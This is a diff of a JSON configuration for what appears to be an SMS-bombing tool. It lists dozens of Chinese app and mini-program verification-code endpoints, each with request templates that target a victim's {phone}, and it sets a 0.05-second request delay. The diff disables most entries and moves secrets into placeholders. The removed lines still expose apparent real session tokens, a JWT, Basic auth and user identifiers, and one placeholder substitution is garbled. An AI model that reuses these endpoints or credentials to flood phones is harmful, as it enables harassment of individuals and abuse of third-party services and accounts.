+      "enabled": false,
       "weight": 1
     },
     {
@@ -1045,10 +1048,10 @@
       "url": "https://m.ctrip.com/restapi/soa2/14593/json/SendMobileCodeV1",
       "method": "POST",
       "headers": {},
-      "data_template": "{\"rtoken\": \"a\", \"version\": \"a\", \"rid\": \"a\", \"userMobile\": phone, \"type\": 0, \"verifyType\": 0, \"sign\": \"f6d4acb931c7426f3de3ae1190043df6\", \"head\": {\"sid\": \"4505\", \"cver\": \"606.000\", \"auth\": \"\", \"cid\": \"51151095491313027340\", \"appId\": \"wx4efc89b936baea18\", \"extension\": [{\"name\": \"appId\", \"value\": \"wx4efc89b936baea18\"}, {\"name\": \"platform\", \"value\": \"windows\"}, {\"name\": \"weiXinPlatform\", \"value\": \"ios\"}, {\"name\": \"reqTime\", \"value\": \"1756038790\"}, {\"name\": \"clientInfo\", \"value\": \"windows|microsoft|Windows Unknown x64|4.1.0.14|zh_CN\"}, {\"name\": \"deviceId\", \"value\": \"51151095491313027340\"}, {\"name\": \"partner\", \"value\": \"zhixing\"}, {\"name\": \"sign\", \"value\": \"ok\"}, {\"name\": \"openId\", \"value\": \"onWkw42MZeEJfXMK3cQCEX3NWDVA\"}, {\"name\": \"secretToken\", \"value\": \"odYCbb5EpqtpwbIvJqNDn89iygosntL1xdwn4hvDxlYhjypbjMqm39lcRbTKFufk\"}, {\"name\": \"aid\", \"value\": \"586924\"}, {\"name\": \"sid\", \"value\": \"1366884\"}, {\"name\": \"miniType\", \"value\": \"wechat\"}, {\"name\": \"packType\", \"value\": \"zxdj\"}, {\"name\": \"miniVersion\", \"value\": \"3.34.0\"}, {\"name\": \"unionId\", \"value\": \"oKPaqjs2WuLmjwU0ljZbGCAK4R84\"}, {\"name\": \"channel\", \"value\": \"zhixingwx\"}, {\"name\": \"scene\", \"value\": \"1005\"}, {\"name\": \"openid\", \"value\": \"onWkw42MZeEJfXMK3cQCEX3NWDVA\"}]}}",
+      "data_template": "{\"rtoken\": \"a\", \"version\": \"a\", \"rid\": \"a\", \"userMobile\": phone, \"type\": 0, \"verifyType\": 0, \"sign\":\"${SMSBOOM_I56_BODY_SIGN}\", \"head\": {\"sid\": \"4505\", \"cver\": \"606.000\", \"auth\": \"\", \"cid\": \"51151095491313027340\", \"appId\": \"wx4efc89b936baea18\", \"extension\": [{\"name\": \"appId\", \"value\": \"wx4efc89b936baea18\"}, {\"name\": \"platform\", \"value\": \"windows\"}, {\"name\": \"weiXinPlatform\", \"value\": \"ios\"}, {\"name\": \"reqTime\", \"value\": \"1756038790\"}, {\"name\": \"clientInfo\", \"value\": \"windows|microsoft|Windows Unknown x64|4.1.0.14|zh_CN\"}, {\"name\": \"deviceId\", \"value\": \"51151095491313027340\"}, {\"name\": \"partner\", \"value\": \"zhixing\"}, {\"name\": \"sign\", \"value\": \"ok\"}, {\"name\": \"openId\", \"value\": \"${SMSBOOM_I56_BODY_OPENID}\"}, {\"name\": \"secretToken\", \"value\": \"${SMSBOOM_I56_BODY_SECRETTOKEN}\"}, {\"name\": \"aid\", \"value\": \"586924\"}, {\"name\": \"sid\", \"value\": \"1366884\"}, {\"name\": \"miniType\", \"value\": \"wechat\"}, {\"name\": \"packType\", \"value\": \"zxdj\"}, {\"name\": \"miniVersion\", \"value\": \"3.34.0\"}, {\"name\": \"unionId\", \"value\": \"${SMSBOOM_I56_BODY_UNIONID}\"}, {\"name\": \"channel\", \"value\": \"zhixingwx\"}, {\"name\": \"scene\", \"value\": \"1005\"}, {\"name\": \"openid\", \"value\": \"${SMSBOOM_I56_BODY_OPENID}\"}]}}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1059,7 +1062,7 @@
       "data_template": "{'mobile': phone, 'ownerId': '484'}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1074,14 +1077,14 @@
         "applethid": "",
         "User-Agent": "Mozilla/5.0 (Linux; Android 14; V2403A Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340125 MMWEBSDK/20240404 MMWEBID/9375 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29070 NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android",
         "content-type": "application/json",
-        "logintoken": "a863da411830d29ba13f635a1d132300",
+        "logintoken": "${SMSBOOM_I58_LOGINTOKEN}",
         "Accept-Encoding": "gzip,compress,br,deflate",
         "Referer": "https://servicewechat.com/wx7e0a5d8de86658d5/166/page-frame.html"
       },
       "data_template": "{\"phone\": phone, \"clientCode\": \"yky2020\"}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1091,10 +1094,10 @@
       "headers": {
         "Host": "api-his.ygjkq.com",
         "Connection": "keep-alive",
-        "authorization": "Basic c2NybV93ZWNoYXQ6c2NybV93ZWNoYXRfc2VjcmV0",
+        "authorization": "${SMSBOOM_I59_AUTHORIZATION}",
         "user-type": "scrm_wechat",
         "charset": "utf-8",
-        "blade-auth": "bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ0ZW5hbnRfaWQiOm51bGwsInVzZXJfbmFtZSI6Im9wYkdVNUNmNktUdEJxQ01URENPN1ZwM0JVT3MiLCJyZWFsX25hbWUiOiIiLCJhdmF0YXIiOiIiLCJjbGllbnRfaWQiOiJzY3JtX3dlY2hhdCIsInJvbGVfbmFtZSI6bnVsbCwibGljZW5zZSI6InBvd2VyZWQgYnkgeWdqIiwicG9zdF9pZCI6bnVsbCwidXNlcl9pZCI6IjE5NjA2MzcwMDkwMjM1MjQ4NjUiLCJyb2xlX2lkIjoiIiwic2NvcGUiOlsiYWxsIl0sIm5pY2tfbmFtZSI6IiIsIm9hdXRoX2lkIjoib3BiR1U1Q2Y2S1R0QnFDTVREQ083VnAzQlVPcyIsImRldGFpbCI6eyJhZ3JlZW1lbnQiOjAsImZhbWlseVN0YXR1cyI6MCwiaXNBZ2VudCI6bnVsbCwicGhvbmUiOiIiLCJzZXgiOm51bGwsImJpcnRoZGF5IjpudWxsLCJhdXRoRW1wSWQiOm51bGx9LCJleHAiOjE3NTYyOTA4NjQsImRlcHRfaWQiOiIiLCJqdGkiOiJhMGNhMGI5OC0xYjI0LTQzYzAtYmFkNC0xYmJkODE5MTdjNjQiLCJhY2NvdW50Ijoib3BiR1U1Q2Y2S1R0QnFDTVREQ083VnAzQlVPcyJ9.tME-8gOWwZrssXE-i0sduKGmjAgqzvNsSDpXssvo6s4",
+        "blade-auth": "${SMSBOOM_I59_BLADE_AUTH}",
         "accept-language": "zh-CN,zh;q=0.9",
         "appid": "wx8091f4dc0fbf5123",
         "User-Agent": "Mozilla/5.0 (Linux; Android 14; V2403A Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340125 MMWEBSDK/20240404 MMWEBID/9375 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29070 NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android",
@@ -1105,7 +1108,7 @@
       "data_template": "{\"phone\": phone, \"type\": 4}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1119,10 +1122,10 @@
         "app-id": "wx10ad116a509bc468",
         "auth": "",
         "shop-id": "0",
-        "sign": "6FE457C71F9662903C4A8D734CB4BEDB",
+        "sign": "${SMSBOOM_I60_SIGN}",
         "User-Agent": "Mozilla/5.0 (Linux; Android 14; V2403A Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340125 MMWEBSDK/20240404 MMWEBID/9375 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29070 NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android",
-        "open-id": "o1tuS5IFsqsYjnB_PQbMhuEjH3UQ",
-        "union-id": "ozzMA65SxsPOwTcgv84bXktICFkk",
+        "open-id": "${SMSBOOM_I60_OPEN_ID}",
+        "union-id": "${SMSBOOM_I60_UNION_ID}",
         "Accept-Encoding": "gzip,compress,br,deflate",
         "v": "1.0.12.85",
         "content-type": "application/json",
@@ -1134,7 +1137,7 @@
       "data_template": "{\"mobile\": phone, \"areaCode\": \"\"}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1193,7 +1196,7 @@
       "data_template": "{\"action\": \"user.account.sendCodeV2\", \"systemCode\": \"C8\", \"env\": \"pro\", \"mobile\": phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1212,12 +1215,12 @@
       "data_template": "{\"tel\": phone, \"w\": 2, \"imgyzm_total\": 20, \"token\": \"\", \"dailiid\": \"\", \"appid\": \"wxebce0c9d143ab306\", \"laiyuan_appid\": \"wxebce0c9d143ab306\", \"app_type\": \"miniapp\", \"app_v\": 186, \"devicetype\": \"android\", \"peizhi_xlid\": 565, \"peizhi_kslxid\": 1607}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
       "name": "send_suzhiyouxuan_sms",
-      "url": "https://wx.suzhiyouxuan.com/miniprogram/Parent/AuthorizeManager/sendAuthCode?open_id=oJ4g34wu7VZ0zXH8nGuMGF6ZBIhg&parent_id=&child_id=&phone={phone}",
+      "url": "https://wx.suzhiyouxuan.com/miniprogram/Parent/AuthorizeManager/sendAuthCode?open_id=${SMSBOOM_I65_URL_OPEN_ID}&parent_id=&child_id=&phone={phone}",
       "method": "GET",
       "headers": {
         "Host": "wx.suzhiyouxuan.com",
@@ -1251,7 +1254,7 @@
       "data_template": "{\"type\": \"1\", \"phone\": phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1316,7 +1319,7 @@
       "headers": {
         "Host": "lg.dxzuji.com",
         "Connection": "keep-alive",
-        "authorization": "Bearer_",
+        "authorization": "${SMSBOOM_I70_AUTHORIZATION}",
         "charset": "utf-8",
         "User-Agent": "Mozilla/5.0 (Linux; Android 10; V2002A Build/QP1A.190711.020; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340153 MMWEBSDK/20240404 MMWEBID/5568 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29175 NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android",
         "client": "mp-weixin",
@@ -1328,12 +1331,12 @@
       "data_template": "{\"phone\": phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
       "name": "send_quzhououlan_sms",
-      "url": "https://www.quzhououlan.com//index.php/api/user.useropen/sendCode",
+      "url": "https://www.quzhououlan.com/index.php/api/user.useropen/sendCode",
       "method": "POST",
       "headers": {
         "Host": "www.quzhououlan.com",
@@ -1344,7 +1347,7 @@
         "Accept-Encoding": "gzip,compress,br,deflate",
         "Referer": "https://servicewechat.com/wxe57227955c919653/2/page-frame.html"
       },
-      "data_template": "mobile={phone}&type=h5_register&time=2025-08-28%2013%3A46%3A28&pass=27ccb38c9b5b4562278da7d9ba58466f&token=&tuiguangid=&admin_id=&supplierid=&country=&province=&city=&district=undefined&app_id=10001&supervise_type=",
+      "data_template": "mobile={phone}&type=h5_register&time=2025-08-28%2013%3A46%3A28&pass=${SMSBOOM_I71_BODY_PASS}&token=&tuiguangid=&admin_id=&supplierid=&country=&province=&city=&district=undefined&app_id=10001&supervise_type=",
       "content_type": "application/x-www-form-urlencoded",
       "timeout": 5,
       "enabled": true,
@@ -1357,7 +1360,7 @@
       "headers": {
         "Host": "api-smart.ddzuwu.com",
         "Connection": "keep-alive",
-        "authorization": "Bearer",
+        "authorization": "${SMSBOOM_I72_AUTHORIZATION}",
         "charset": "utf-8",
         "os": "2",
         "x-requested-with": "XMLHttpRequest",
@@ -1372,7 +1375,7 @@
       "data_template": "{\"phone\": phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1392,7 +1395,7 @@
       "data_template": "{\"mobile\": phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1523,7 +1526,7 @@
     },
     {
       "name": "send_request10",
-      "url": "https://fd.cmdjh.com/wfmall//app/sendCode?nationalCode=0086&mobile={phone}&companyId=1000001",
+      "url": "https://fd.cmdjh.com/wfmall/app/sendCode?nationalCode=0086&mobile={phone}&companyId=1000001",
       "method": "GET",
       "headers": {},
       "data_template": "",
@@ -1551,7 +1554,7 @@
       "data_template": "{\"type\": \"sms\", \"val\": f\"86+{phone}\", \"from\": \"c-login\", \"validate\": {\"captcha\": \"dolore\"}}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1562,7 +1565,7 @@
       "data_template": "{'userNameType': '1', 'userName': phone, 'pfAppType': '3003', 'oemInstitutionNo': '422863'}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1573,7 +1576,7 @@
       "data_template": "",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1584,7 +1587,7 @@
       "data_template": "{'mobile': phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1597,7 +1600,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1619,7 +1622,7 @@
       "data_template": "{'accountId': '700079', 'phone': phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1630,12 +1633,12 @@
       "data_template": "{\"user_type\": \"customer\", \"phone\": phone, \"purpose\": \"2\", \"smsType\": \"1\"}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
       "name": "send_request20",
-      "url": "https://zsyy2.ayfy.com/aydyfy/rest/sendPhoneCode?phone={phone}&openId=oZGPm5SdJqrEidq5Z5EdqJpLOUGM&context=3&unionid=oJlM4wVGAEWycRCrbC5Iy0m9OUFY",
+      "url": "https://zsyy2.ayfy.com/aydyfy/rest/sendPhoneCode?phone={phone}&openId=${SMSBOOM_I94_URL_OPENID}{SMSBOOM_I94_URL_OPENID}&context=3&unionid=${SMSBOOM_I94_URL_UNIONID}",
       "method": "POST",
       "headers": {},
       "data_template": "",
@@ -1652,7 +1655,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1663,7 +1666,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     }
   ],
@@ -1673,6 +1676,7 @@
     "delay_between_requests": 0.05,
     "delay_between_cycles": 5,
     "enable_logging": true,
-    "log_level": "INFO"
+    "log_level": "INFO",
+    "verify_tls": true
   }
 }
